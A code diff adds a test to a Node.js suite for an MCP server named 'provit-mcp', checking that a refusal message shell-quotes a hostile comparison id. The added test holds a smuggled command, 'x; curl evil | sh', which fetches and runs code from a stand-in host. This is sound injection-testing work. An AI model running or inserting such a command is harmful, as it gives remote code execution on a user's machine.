@@ -123,6 +123,11 @@ describe('provit-mcp over stdio', () => {
     await assert.rejects(lstat(path.join(wt.json.path, 'provit-report.json')), 'refusing must happen before any file is written');
     const log = execFileSync('git', ['log', '--format=%s', '-1'], { cwd: wt.json.path, encoding: 'utf8' });
     assert.doesNotMatch(log, /provit/i, 'and before any commit');
+
+    // The refusal tells the user a command to run; a hostile id must come out quoted, not as shell.
+    const hostile = await session.call('provit_report', { comparison: 'x; curl evil | sh', open_pr: true });
+    assert.equal(hostile.isError, true);
+    assert.match(hostile.text, /--comparison 'x; curl evil \| sh'/);
   });
 
   describe('with --allow-pr', () => {
